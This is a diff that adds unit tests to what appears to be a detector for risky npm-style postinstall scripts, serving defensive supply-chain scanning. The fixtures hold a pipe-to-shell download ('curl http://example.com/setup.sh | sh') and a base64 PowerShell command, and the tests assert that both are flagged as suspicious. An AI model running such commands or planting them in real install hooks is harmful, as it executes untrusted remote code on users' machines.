@@ -86,3 +86,30 @@ def test_normal_lifecycle_command_requires_review():
     assert result["has_lifecycle_scripts"] is True
     assert result["risk"] == "review"
     assert result["suspicious_patterns"] == []
+
+def test_detects_remote_download_category():
+    package = {
+        "scripts": {
+            "postinstall": "curl http://example.com/setup.sh | sh"
+        }
+    }
+
+    result = analyze_scripts(package)
+
+    assert result["risk"] == "suspicious"
+    assert "remote_download" in result["suspicious_categories"]
+    assert "curl " in result["suspicious_patterns"]
+
+
+def test_detects_multiple_suspicious_categories():
+    package = {
+        "scripts": {
+            "postinstall": "powershell -Command base64"
+        }
+    }
+
+    result = analyze_scripts(package)
+
+    assert result["risk"] == "suspicious"
+    assert "command_execution" in result["suspicious_categories"]
+    assert "obfuscation" in result["suspicious_categories"]
